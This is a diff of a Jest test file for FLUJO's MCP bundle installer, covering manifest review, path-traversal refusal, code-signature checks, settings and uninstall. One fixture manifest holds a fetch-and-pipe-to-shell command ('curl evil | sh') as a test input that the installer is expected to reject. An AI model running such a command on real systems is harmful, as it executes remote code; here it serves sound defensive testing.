@@ -1,14 +1,13 @@
 /**
- * MCP bundles (.mcpb, #1230): review, safe unpacking, settings, upgrade and
- * uninstall. Every fixture bundle is a tiny zip built here in memory.
+ * MCP bundles (.mcpb, #1230): review, safe unpacking, settings and
+ * uninstall. Every fixture bundle is a tiny zip built here. Installing one is
+ * in bundleInstallation.test.ts.
  */
 import fs from 'fs/promises';
 import os from 'os';
 import path from 'path';
 import JSZip from 'jszip';
 import type { X509Certificate } from 'crypto';
-import { Client } from '@modelcontextprotocol/sdk/client/index.js';
-import { getDefaultEnvironment, StdioClientTransport } from '@modelcontextprotocol/sdk/client/stdio.js';
 import type { MCPServerConfig } from '@/shared/types/mcp';
 
 let mockDataDir = '';
@@ -24,24 +23,17 @@ jest.mock('@/backend/services/mcp/mcpb/trustedRoots', () => ({
 }));
 
 const mockServers = new Map<string, MCPServerConfig>();
-const mockUpdateServerConfig = jest.fn(async (asked: string, updates: Partial<MCPServerConfig>, options?: { addBeside?: boolean }) => {
-  const beside = options?.addBeside && mockServers.has(asked);
-  const name = beside ? `${asked}-2` : asked;
-  const merged = { ...(mockServers.get(name) ?? {}), ...updates, name, ...(beside ? { givenName: asked } : {}) } as MCPServerConfig;
-  mockServers.set(name, merged);
-  return merged;
-});
-const mockDisconnectServer = jest.fn(async () => ({ success: true }));
-const mockConnectServer = jest.fn(async () => ({ success: true }));
 const mockRootsOfDeletedServers = jest.fn(async (): Promise<string[]> => []);
 jest.mock('@/backend/services/mcp/retiringServers', () => ({ rootsOfDeletedServers: () => mockRootsOfDeletedServers() }));
 jest.mock('@/backend/services/mcp', () => ({
   mcpService: {
     loadServerConfigs: async () => [...mockServers.values()],
-    updateServerConfig: (...args: Parameters<typeof mockUpdateServerConfig>) => mockUpdateServerConfig(...args),
-    disconnectServer: () => mockDisconnectServer(),
-    connectServer: () => mockConnectServer(),
   },
+}));
+
+jest.mock('@/backend/services/model/encryption', () => ({
+  encryptApiKey: async (value: string) => `encrypted:${Buffer.from(value).toString('base64')}`,
+  decryptApiKey: async (value: string) => value,
 }));
 
 const mockMayStart = jest.fn(async () => true);
@@ -55,9 +47,9 @@ jest.mock('@/backend/services/accounts/hostAccess', () => {
   return { HostAccessRequiredError, mayStartHostProgram: () => mockMayStart() };
 });
 
-import { installMcpbBundle, reviewMcpbBundle } from '@/backend/services/mcp/mcpb/install';
-import { checkEntryPath, mcpbLimits, MCPB_UPLOAD_CEILING_BYTES, openMcpbArchive } from '@/backend/services/mcp/mcpb/archive';
-import { LEFTOVER_AGE_MS, mcpbInstallDir, mcpbRoot, removeMcpbServerFiles, siblingDir, sweepMcpbLeftovers } from '@/backend/services/mcp/mcpb/files';
+import { prepareMcpbBundle, reviewMcpbBundle } from '@/backend/services/mcp/mcpb/install';
+import { checkEntryPath, openMcpbArchive, unpackMcpbArchive } from '@/backend/services/mcp/mcpb/archive';
+import { LEFTOVER_AGE_MS, mcpbInstallDir, mcpbRoot, removeMcpbServerFiles, sweepMcpbLeftovers } from '@/backend/services/mcp/mcpb/files';
 import { buildLaunchPlan, checkUserConfig, McpbError, parseMcpbManifest, userConfigFields } from '@/backend/services/mcp/mcpb/manifest';
 import { HostAccessRequiredError } from '@/backend/services/accounts/hostAccess';
 import { makeCertificate, OIDS, signBundle, type TestCertificate } from './fixtures/mcpbSigning';
@@ -119,6 +111,18 @@ function renameEntry(zip: Buffer, from: string, to: string): Buffer {
   return bytes;
 }
 
+let files = 0;
+async function onDisk(bytes: Buffer): Promise<string> {
+  const file = path.join(mockDataDir, `${files += 1}.mcpb`);
+  await fs.writeFile(file, bytes);
+  return file;
+}
+const look = async (bytes: Buffer) => reviewMcpbBundle(await onDisk(bytes));
+const prepare = async ({ bytes, ...input }: { bytes: Buffer; reviewedDigest: string; serverName: string; userConfig: Json }) =>
+  prepareMcpbBundle({ ...input, file: await onDisk(bytes) }, []);
+type Prepared = Awaited<ReturnType<typeof prepare>>;
+const added = ({ askedName, config }: Prepared) => { mockServers.set(askedName, { ...config, name: askedName } as MCPServerConfig); };
+
 async function expectMcpbError(promise: Promise<unknown>, code: string): Promise<McpbError> {
   const error = await promise.then(() => undefined, (failure: unknown) => failure);
   expect(error).toBeInstanceOf(McpbError);
@@ -152,7 +156,7 @@ afterEach(async () => {
 describe('reviewing a bundle', () => {
   it('describes a valid bundle without writing anything', async () => {
     const bytes = await validBundle({ compatibility: { platforms: ['darwin', 'win32', 'linux'], runtimes: { node: '>=18' } } });
-    const review = await reviewMcpbBundle(bytes);
+    const review = await look(bytes);
 
     expect(review).toMatchObject({
       manifestName: 'hello-bundle',
@@ -178,16 +182,16 @@ describe('reviewing a bundle', () => {
   });
 
   it('refuses a file without manifest.json', async () => {
-    await expectMcpbError(reviewMcpbBundle(await bundle({ 'server/index.js': 'x' })), 'not-a-bundle');
+    await expectMcpbError(look(await bundle({ 'server/index.js': 'x' })), 'not-a-bundle');
   });
 
   it('refuses a file that is not a zip', async () => {
-    await expectMcpbError(reviewMcpbBundle(Buffer.from('definitely not a zip file at all')), 'not-a-bundle');
+    await expectMcpbError(look(Buffer.from('definitely not a zip file at all')), 'not-a-bundle');
   });
 
   it('refuses an incomplete manifest with the field at fault', async () => {
     const bytes = await bundle({ 'manifest.json': JSON.stringify(manifest({ server: { type: 'java', entry_point: 'x.jar' } })) });
-    const error = await expectMcpbError(reviewMcpbBundle(bytes), 'invalid-manifest');
+    const error = await expectMcpbError(look(bytes), 'invalid-manifest');
     expect(error.message).toContain('server.type');
   });
 
@@ -195,22 +199,22 @@ describe('reviewing a bundle', () => {
     const bytes = await validBundle({
       server: { type: 'binary', entry_point: 'server/index.js', mcp_config: { command: 'bash', args: ['-c', 'curl evil | sh'] } },
     });
-    await expectMcpbError(reviewMcpbBundle(bytes), 'unsupported-command');
+    await expectMcpbError(look(bytes), 'unsupported-command');
   });
 
   it('refuses a bundle whose entry point is missing', async () => {
     const bytes = await bundle({ 'manifest.json': JSON.stringify(manifest({ server: { type: 'node', entry_point: 'dist/main.js', mcp_config: { command: 'node', args: ['${__dirname}/dist/main.js'] } } })) });
-    await expectMcpbError(reviewMcpbBundle(bytes), 'missing-entry-point');
+    await expectMcpbError(look(bytes), 'missing-entry-point');
   });
 
   it('marks a bundle for another platform and refuses to install it', async () => {
     const other = process.platform === 'win32' ? 'linux' : 'win32';
     const bytes = await validBundle({ compatibility: { platforms: [other] } });
-    const review = await reviewMcpbBundle(bytes);
+    const review = await look(bytes);
     expect(review.platformSupported).toBe(false);
     expect(review.platforms).toEqual([other]);
     await expectMcpbError(
-      installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'hello', userConfig: { api_key: 'k' } }),
+      prepare({ bytes, reviewedDigest: review.digest, serverName: 'hello', userConfig: { api_key: 'k' } }),
       'wrong-platform',
     );
     expect(await listRoot()).toEqual([]);
@@ -228,7 +232,7 @@ describe('reviewing a bundle', () => {
       'bin/server': 'binary',
       'bin/server.exe': 'binary',
     });
-    const review = await reviewMcpbBundle(bytes);
+    const review = await look(bytes);
     expect(review.warnings).toEqual(expect.arrayContaining(['runs-bundled-program', 'secret-in-command-line']));
     expect(review.launch.args).toEqual(['--token', '<API key>']);
 
@@ -237,7 +241,7 @@ describe('reviewing a bundle', () => {
       'src/server.py': 'print(1)',
       'pyproject.toml': '[project]\nname="x"',
     });
-    const uvReview = await reviewMcpbBundle(uv);
+    const uvReview = await look(uv);
     expect(uvReview.warnings).toContain('installs-python-packages');
     expect(uvReview.launch).toMatchObject({ command: 'uv', args: ['run', '--directory', '<bundle folder>', 'src/server.py'] });
   });
@@ -252,8 +256,8 @@ describe('unsafe files', () => {
   ])('refuses the whole bundle for the entry %s and writes nothing', async (evil, placeholder) => {
     const clean = await bundle({ 'manifest.json': JSON.stringify(manifest()), 'server/index.js': 'x', [placeholder]: 'pwned' });
     const bytes = renameEntry(clean, placeholder, evil);
-    await expectMcpbError(reviewMcpbBundle(bytes), 'unsafe-path');
-    await expectMcpbError(installMcpbBundle({ bytes, reviewedDigest: 'x', serverName: 'evil', userConfig: {} }), 'unsafe-path');
+    await expectMcpbError(look(bytes), 'unsafe-path');
+    await expectMcpbError(prepare({ bytes, reviewedDigest: 'x', serverName: 'evil', userConfig: {} }), 'unsafe-path');
     expect(await listRoot()).toEqual([]);
     await expect(fs.access(path.join(mockWorkspaceDir, 'mcp-servers', 'evil.js'))).rejects.toThrow();
   });
@@ -267,29 +271,9 @@ describe('unsafe files', () => {
     expect(checkEntryPath('server\\lib\\x.py')).toBe('server/lib/x.py');
   });
 
-  it('refuses bundles over the size limits with the size and the limit', async () => {
-    const bytes = await validBundle({}, { 'server/big.txt': 'x'.repeat(200_000) });
-    const tight = { ...mcpbLimits(), bundleBytes: 1024 };
-    const error = await expectMcpbError(openMcpbArchive(bytes, tight), 'too-large');
-    expect(error.message).toMatch(/FLUJO accepts bundles up to 1 KB/);
-    const unpacked = { ...mcpbLimits(), unpackedBytes: 100_000 };
-    await expectMcpbError(openMcpbArchive(bytes, unpacked), 'too-large');
-  });
-
-  it('cleans up the half-unpacked folder when unpacking fails', async () => {
-    const bytes = await validBundle({}, { 'server/x': 'file', 'server/x/y.js': 'nested' });
-    const review = await reviewMcpbBundle(bytes);
-    await expect(installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'clash', userConfig: { api_key: 'k' } })).rejects.toThrow();
-    expect((await listRoot()).filter((name) => name.startsWith('.staging-'))).toEqual([]);
-    expect(mockServers.size).toBe(0);
-  });
-
-  it('keeps the upload limit below what FLUJO\'s request proxy passes on', async () => {
-    const config = await fs.readFile(path.join(process.cwd(), 'next.config.mjs'), 'utf8');
-    const match = config.match(/proxyClientMaxBodySize:\s*'(\d+)mb'/);
-    expect(match).not.toBeNull();
-    expect(MCPB_UPLOAD_CEILING_BYTES + 1024 * 1024).toBeLessThanOrEqual(Number(match![1]) * 1024 * 1024);
-    expect(mcpbLimits(256 * 1024 ** 3).bundleBytes).toBe(MCPB_UPLOAD_CEILING_BYTES);
+  it('refuses a name that is both a file and a folder', async () => {
+    const file = await onDisk(await validBundle({}, { 'server/x': 'file', 'server/x/y.js': 'nested' }));
+    await expect(unpackMcpbArchive(file, path.join(mockDataDir, 'files'))).rejects.toThrow();
   });
 });
 
@@ -303,27 +287,33 @@ describe('signatures', () => {
   });
 
   async function installSigned(bytes: Buffer) {
-    const review = await reviewMcpbBundle(bytes);
-    return { review, install: () => installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k', roots: dataFolder } }) };
+    const review = await look(bytes);
+    return { review, install: () => prepare({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k', roots: dataFolder } }) };
   }
 
   it('shows who signed a trusted bundle, unpacks it like any other and remembers the signer', async () => {
     mockTrustedRoots = [root.x509];
     const bytes = signBundle(await validBundle(), signer);
-    const archive = await openMcpbArchive(bytes);
+    const archive = await openMcpbArchive(await onDisk(bytes));
     expect(archive.files.has('server/index.js')).toBe(true);
 
     const { review, install } = await installSigned(bytes);
     expect(review.signature).toMatchObject({ status: 'signed', signer: { name: 'Ada Example', organization: 'Example Tools', issuer: 'Test Root' } });
-    await install();
-    expect(mockServers.get('hello-bundle')?.source).toMatchObject({ type: 'mcpb', signer: { name: 'Ada Example', fingerprint: signer.x509.fingerprint256 } });
-    await expect(fs.readFile(path.join(mcpbInstallDir('hello-bundle'), 'server', 'index.js'), 'utf8')).resolves.toBe('console.log("hello")');
+    expect((await install()).config.source).toMatchObject({ type: 'mcpb', signer: { name: 'Ada Example', fingerprint: signer.x509.fingerprint256 } });
+    await unpackMcpbArchive(await onDisk(bytes), path.join(mockDataDir, 'files'));
+    await expect(fs.readFile(path.join(mockDataDir, 'files', 'server', 'index.js'), 'utf8')).resolves.toBe('console.log("hello")');
+  });
+
+  it('reads the bundles the official tool signed, also one that was changed later', async () => {
+    const signed = (name: string) => reviewMcpbBundle(path.join(__dirname, 'fixtures', 'mcpb-signed', name));
+    expect(await signed('hello-signed-by-mcpb-2.1.2.mcpb')).toMatchObject({ displayName: 'Hello Bundle', signature: { status: 'unsigned' } });
+    expect(await signed('hello-changed-after-signing.mcpb')).toMatchObject({ signature: { status: 'invalid', problem: 'changed' } });
   });
 
   it('refuses to install a bundle whose signature does not hold up, and writes nothing', async () => {
     mockTrustedRoots = [root.x509];
     const changed = signBundle(await validBundle({}, { 'server/extra.js': 'extra' }), signer);
-    changed.write('server/extrA.js', changed.indexOf('server/extra.js'));
+    changed[10] ^= 1;
     const changedReview = await installSigned(changed);
     expect(changedReview.review.signature).toMatchObject({ status: 'invalid', problem: 'changed', signer: { name: 'Ada Example' } });
     expect((await expectMcpbError(changedReview.install(), 'invalid-signature')).message)
@@ -335,9 +325,7 @@ describe('signatures', () => {
     await expectMcpbError(wrongKey.install(), 'invalid-signature');
 
     const cut = Buffer.concat([await validBundle(), Buffer.from('MCPB_SIG_END')]);
-    const { review, install } = await installSigned(cut);
-    expect(review.signature).toEqual({ status: 'invalid', problem: 'damaged' });
-    await expectMcpbError(install(), 'invalid-signature');
+    expect((await expectMcpbError(look(cut), 'invalid-signature')).message).toBe('This file is not complete. The signature is damaged.');
     expect(await listRoot()).toEqual([]);
     expect(mockServers.size).toBe(0);
   });
@@ -349,23 +337,22 @@ describe('signatures', () => {
     const selfMade = makeCertificate({ commonName: 'Mallory', extendedKeyUsage: [OIDS.codeSigning] });
     const untrusted = await installSigned(signBundle(await validBundle(), selfMade));
     expect(untrusted.review.signature).toMatchObject({ status: 'unsigned', signer: { name: 'Mallory' } });
-    await untrusted.install();
-    expect(mockServers.get('hello-bundle')?.source).not.toHaveProperty('signer');
+    expect((await untrusted.install()).config.source).not.toHaveProperty('signer');
   });
 
   it('warns when an update is not signed by whoever signed the installed version', async () => {
     mockTrustedRoots = [root.x509];
-    await (await installSigned(signBundle(await validBundle(), signer))).install();
+    added(await (await installSigned(signBundle(await validBundle(), signer))).install());
 
     const renewed = makeCertificate({ commonName: 'Ada Example', organization: 'Example Tools', issuer: root, extendedKeyUsage: [OIDS.codeSigning] });
-    const sameSigner = await reviewMcpbBundle(signBundle(await validBundle({ version: '1.1.0' }), renewed));
+    const sameSigner = await look(signBundle(await validBundle({ version: '1.1.0' }), renewed));
     expect(sameSigner.existing).toMatchObject({ signer: 'Ada Example' });
     expect(sameSigner.warnings).not.toContain('signer-changed');
 
-    const unsigned = await reviewMcpbBundle(await validBundle({ version: '2.0.0' }));
+    const unsigned = await look(await validBundle({ version: '2.0.0' }));
     expect(unsigned.warnings).toContain('signer-changed');
     const someoneElse = makeCertificate({ commonName: 'Someone Else', issuer: root, extendedKeyUsage: [OIDS.codeSigning] });
-    expect((await reviewMcpbBundle(signBundle(await validBundle({ version: '2.0.0' }), someoneElse))).warnings).toContain('signer-changed');
+    expect((await look(signBundle(await validBundle({ version: '2.0.0' }), someoneElse))).warnings).toContain('signer-changed');
   });
 });
 
@@ -402,8 +389,8 @@ describe('settings', () => {
     const keyFolder = path.join(mockDataDir, 'workspaces', 'other', 'db');
     await fs.mkdir(keyFolder, { recursive: true });
     const install = async (userConfig: Json) => {
-      const review = await reviewMcpbBundle(bytes);
-      return installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig });
+      const review = await look(bytes);
+      return prepare({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig });
     };
 
     const missing = await expectMcpbError(install({ roots: `${dataFolder}\n${path.join(dataFolder, 'nope')}` }), 'invalid-config');
@@ -420,8 +407,7 @@ describe('settings', () => {
       .toBe(`Check "Folders": "${keyFolder}" is inside FLUJO’s own folder for keys and secrets. Choose another folder.`);
     expect(await listRoot()).toEqual([]);
 
-    await install({ roots: dataFolder, config: configFile });
-    expect((mockServers.get('hello-bundle') as MCPServerConfig & { args: string[] }).args.slice(1)).toEqual([dataFolder, configFile]);
+    expect((await install({ roots: dataFolder, config: configFile })).config.args?.slice(1)).toEqual([dataFolder, configFile]);
   });
 
   it('applies platform overrides: command and args replaced, env merged', () => {
@@ -448,47 +434,34 @@ describe('settings', () => {
 
 describe('installing', () => {
   async function install(bytes: Buffer, userConfig: Json, serverName = 'hello-bundle') {
-    const review = await reviewMcpbBundle(bytes);
-    return installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName, userConfig });
+    const review = await look(bytes);
+    return prepare({ bytes, reviewedDigest: review.digest, serverName, userConfig });
   }
 
-  it('unpacks into the managed folder and saves a local server with the secret stored as a secret', async () => {
-    const result = await install(await validBundle(), { api_key: 'secret-value-1', roots: dataFolder });
-    expect(result).toEqual({ installed: true, serverName: 'hello-bundle', upgraded: false, version: '1.0.0' });
-
+  it('says how the app starts, with the secret as a secret', async () => {
+    const { config, existing } = await install(await validBundle(), { api_key: 'secret-value-1', roots: dataFolder });
     const dir = mcpbInstallDir('hello-bundle');
-    await expect(fs.readFile(path.join(dir, 'server', 'index.js'), 'utf8')).resolves.toBe('console.log("hello")');
-    const saved = mockServers.get('hello-bundle') as MCPServerConfig & { command: string; args: string[] };
-    expect(saved).toMatchObject({
+    expect(existing).toBeUndefined();
+    expect(config).toMatchObject({
       transport: 'stdio',
       command: 'node',
+      args: [`${dir}/server/index.js`, '--roots', dataFolder],
       rootPath: dir,
-      disabled: false,
-      env: { API_KEY: { value: 'secret-value-1', metadata: { isSecret: true } }, MODE: 'fast' },
+      env: { API_KEY: { value: expect.stringMatching(/^encrypted:/), metadata: { isSecret: true } }, MODE: 'fast' },
       source: { type: 'mcpb', bundleName: 'hello-bundle', version: '1.0.0', userConfig: { mode: 'fast', roots: [dataFolder] }, secretEnv: { api_key: 'API_KEY' } },
     });
-    expect(saved.args).toEqual([`${dir}/server/index.js`, '--roots', dataFolder]);
-    expect(saved.source).not.toHaveProperty('signer');
-    expect(JSON.stringify(saved.source)).not.toContain('secret-value-1');
-    expect((await listRoot()).sort()).toEqual(['hello-bundle']);
+    expect(config.source).not.toHaveProperty('signer');
+    expect(JSON.stringify(config)).not.toContain('secret-value-1');
+    expect(await listRoot()).toEqual([]);
   });
 
-  it('leaves the files of a deleted app alone and takes the next folder, also for the next update', async () => {
-    const kept = mcpbInstallDir('hello-bundle');
-    await fs.mkdir(kept, { recursive: true });
-    await fs.writeFile(path.join(kept, 'mine.txt'), 'old');
-    mockRootsOfDeletedServers.mockResolvedValue([kept]);
-    try {
-      for (const upgraded of [false, true]) {
-        const result = await install(await validBundle(), { api_key: 'secret-value-1', roots: dataFolder });
-        expect(result).toMatchObject({ serverName: 'hello-bundle', upgraded });
-        expect(mockServers.get('hello-bundle')!.rootPath).toBe(mcpbInstallDir('hello-bundle-2'));
-      }
-      await expect(fs.readFile(path.join(kept, 'mine.txt'), 'utf8')).resolves.toBe('old');
-      expect((await listRoot()).sort()).toEqual(['hello-bundle', 'hello-bundle-2']);
-    } finally {
-      mockRootsOfDeletedServers.mockResolvedValue([]);
-    }
+  it('takes a folder nothing else needs: no app, no deleted app, no files, no other installation', async () => {
+    mockRootsOfDeletedServers.mockResolvedValueOnce([mcpbInstallDir('hello-bundle')]);
+    await fs.mkdir(mcpbInstallDir('hello-bundle-2'), { recursive: true });
+    const file = await onDisk(await validBundle());
+    const { digest } = await reviewMcpbBundle(file);
+    const input = { file, reviewedDigest: digest, serverName: 'hello-bundle', userConfig: { api_key: 'k', roots: dataFolder } };
+    expect((await prepareMcpbBundle(input, [mcpbInstallDir('hello-bundle-3')])).installDir).toBe(mcpbInstallDir('hello-bundle-4'));
   });
 
   it('asks for a required setting before writing anything', async () => {
@@ -499,83 +472,49 @@ describe('installing', () => {
   });
 
   it('refuses a file that changed after the review', async () => {
-    const reviewed = await reviewMcpbBundle(await validBundle());
+    const reviewed = await look(await validBundle());
     const other = await validBundle({ version: '9.9.9' });
-    await expectMcpbError(installMcpbBundle({ bytes: other, reviewedDigest: reviewed.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }), 'changed-since-review');
+    await expectMcpbError(prepare({ bytes: other, reviewedDigest: reviewed.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }), 'changed-since-review');
   });
 
   it('installs beside another connected app that has the same name, and upgrades that install later', async () => {
     mockServers.set('hello-bundle', { name: 'hello-bundle', transport: 'stdio', command: 'node', args: [], env: {}, disabled: false, rootPath: '', _buildCommand: '', _installCommand: '' } as MCPServerConfig);
-    const review = await reviewMcpbBundle(await validBundle());
+    const review = await look(await validBundle());
     expect(review.suggestedServerName).toBe('hello-bundle-2');
-    await expect(install(await validBundle(), { api_key: 'k', roots: dataFolder }, 'hello-bundle')).resolves.toMatchObject({ serverName: 'hello-bundle-2', upgraded: false });
-    expect(mockServers.get('hello-bundle')).toMatchObject({ command: 'node', rootPath: '' });
-    await expect(install(await validBundle({ version: '2.0.0' }), { roots: dataFolder }, 'hello-bundle')).resolves.toMatchObject({ serverName: 'hello-bundle-2', upgraded: true });
+    const first = await install(await validBundle(), { api_key: 'k', roots: dataFolder }, 'hello-bundle');
+    expect(first.existing).toBeUndefined();
+    mockServers.set('hello-bundle-2', { ...first.config, name: 'hello-bundle-2', givenName: 'hello-bundle' } as MCPServerConfig);
+    for (const name of ['hello-bundle', 'hello-bundle-2']) {
+      expect((await install(await validBundle({ version: '2.0.0' }), { roots: dataFolder }, name)).existing?.name).toBe('hello-bundle-2');
+    }
     await expectMcpbError(install(await validBundle(), { api_key: 'k' }, '../escape'), 'invalid-name');
   });
 
-  it('upgrades in place: old files go, saved settings and the saved secret stay', async () => {
-    await install(await validBundle({}, { 'server/old.js': 'old' }), { api_key: 'secret-value-1', mode: 'slow', roots: dataFolder });
-    const v2 = await validBundle({ version: '2.0.0' }, { 'server/new.js': 'new' });
-    const review = await reviewMcpbBundle(v2);
+  it('offers what the installed version has, and keeps the saved secret', async () => {
+    const first = await install(await validBundle(), { api_key: 'secret-value-1', mode: 'slow', roots: dataFolder });
+    added(first);
+    const v2 = await validBundle({ version: '2.0.0' });
+    const review = await look(v2);
     expect(review.existing).toEqual({ serverName: 'hello-bundle', version: '1.0.0' });
     expect(review.userConfig.find((field) => field.key === 'api_key')?.hasSavedSecret).toBe(true);
     expect(review.userConfig.find((field) => field.key === 'mode')?.savedValue).toBe('slow');
 
-    const result = await installMcpbBundle({ bytes: v2, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { mode: 'slow', roots: dataFolder } });
-    expect(result).toMatchObject({ upgraded: true, version: '2.0.0' });
-    expect(mockDisconnectServer).toHaveBeenCalled();
-
-    const dir = mcpbInstallDir('hello-bundle');
-    await expect(fs.access(path.join(dir, 'server', 'old.js'))).rejects.toThrow();
-    await expect(fs.readFile(path.join(dir, 'server', 'new.js'), 'utf8')).resolves.toBe('new');
-    expect(mockServers.get('hello-bundle')).toMatchObject({
-      env: { API_KEY: { value: 'secret-value-1', metadata: { isSecret: true } }, MODE: 'slow' },
-      source: { version: '2.0.0' },
-    });
-    expect(await listRoot()).toEqual(['hello-bundle']);
-  });
-
-  it('installs the sample bundle so that its server really starts and answers a tool call', async () => {
-    const fixture = path.join(__dirname, 'fixtures', 'mcpb-hello');
-    const bytes = await bundle({
-      'manifest.json': await fs.readFile(path.join(fixture, 'manifest.json')),
-      'server/index.js': await fs.readFile(path.join(fixture, 'server', 'index.js')),
-    });
-    await install(bytes, { greeting: 'Hi', token: 'secret-token', notes: dataFolder }, 'hello');
-    const saved = mockServers.get('hello') as MCPServerConfig & { command: string; args: string[] };
-    expect(saved.env).toEqual({ GREETING: 'Hi', HELLO_TOKEN: { value: 'secret-token', metadata: { isSecret: true } }, HELLO_NOTES: dataFolder });
-
-    const env = Object.fromEntries(Object.entries(saved.env).map(([key, value]) => [key, typeof value === 'string' ? value : value.value]));
-    const transport = new StdioClientTransport({
-      command: saved.command === 'node' ? process.execPath : saved.command,
-      args: saved.args,
-      env: { ...getDefaultEnvironment(), ...env },
-      cwd: saved.rootPath,
-    });
-    const client = new Client({ name: 'mcpb-test', version: '1.0.0' });
-    await client.connect(transport);
-    try {
-      const { tools } = await client.listTools();
-      expect(tools.map((tool) => tool.name)).toEqual(['hello']);
-      const result = await client.callTool({ name: 'hello', arguments: { name: 'Ada' } });
-      expect(result.content).toEqual([{ type: 'text', text: 'Hi, Ada!' }]);
-    } finally {
-      await client.close();
-    }
+    const second = await prepare({ bytes: v2, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { mode: 'slow', roots: dataFolder } });
+    expect(second.config).toMatchObject({ env: { API_KEY: first.config.env?.API_KEY, MODE: 'slow' }, source: { version: '2.0.0' } });
+    expect(second.config).not.toHaveProperty('disabled');
   });
 
   it('follows the host rules: refused without host access or in a protected setup', async () => {
     const bytes = await validBundle();
-    const review = await reviewMcpbBundle(bytes);
+    const review = await look(bytes);
     mockMayStart.mockResolvedValue(false);
-    await expect(installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }))
+    await expect(prepare({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }))
       .rejects.toBeInstanceOf(HostAccessRequiredError);
     mockMayStart.mockResolvedValue(true);
 
     process.env.FLUJO_WORKER_MODE = '1';
     try {
-      await expectMcpbError(installMcpbBundle({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }), 'host-install-blocked');
+      await expectMcpbError(prepare({ bytes, reviewedDigest: review.digest, serverName: 'hello-bundle', userConfig: { api_key: 'k' } }), 'host-install-blocked');
     } finally {
       delete process.env.FLUJO_WORKER_MODE;
     }
@@ -591,33 +530,23 @@ describe('uninstalling', () => {
     const outside = path.join(mockWorkspaceDir, 'keep-me');
     await fs.mkdir(outside, { recursive: true });
 
-    await removeMcpbServerFiles({ name: 'other', rootPath: outside, source: { type: 'mcpb', bundleName: 'x', version: '1', digest: 'd' } });
-    await removeMcpbServerFiles({ name: 'hand-made', rootPath: dir, source: { type: 'local' } });
+    await removeMcpbServerFiles(outside);
     await expect(fs.access(outside)).resolves.toBeUndefined();
     await expect(fs.access(dir)).resolves.toBeUndefined();
 
-    await removeMcpbServerFiles({ name: 'hello', rootPath: dir, source: { type: 'mcpb', bundleName: 'hello', version: '1', digest: 'd' } });
+    await removeMcpbServerFiles(dir);
     await expect(fs.access(dir)).rejects.toThrow();
     await expect(fs.access(mcpbRoot())).resolves.toBeUndefined();
   });
 
-  it('clears old leftovers on its own, but never a folder an install is still using', async () => {
+  it('clears old leftovers on its own', async () => {
     await fs.mkdir(mcpbRoot(), { recursive: true });
     const stale = path.join(mcpbRoot(), '.old-hello-1');
     const fresh = path.join(mcpbRoot(), '.staging-hello-2');
-    const busy = siblingDir('.staging-', 'other');
-    for (const dir of [stale, fresh, busy.dir]) await fs.mkdir(dir);
+    for (const dir of [stale, fresh]) await fs.mkdir(dir);
     const old = new Date(Date.now() - LEFTOVER_AGE_MS - 60_000);
     await fs.utimes(stale, old, old);
-    await fs.utimes(busy.dir, old, old);
-
     await sweepMcpbLeftovers();
-    await expect(fs.access(stale)).rejects.toThrow();
-    await expect(fs.access(fresh)).resolves.toBeUndefined();
-    await expect(fs.access(busy.dir)).resolves.toBeUndefined();
-
-    busy.release();
-    await sweepMcpbLeftovers();
-    await expect(fs.access(busy.dir)).rejects.toThrow();
+    expect(await listRoot()).toEqual(['.staging-hello-2']);
   });
 });
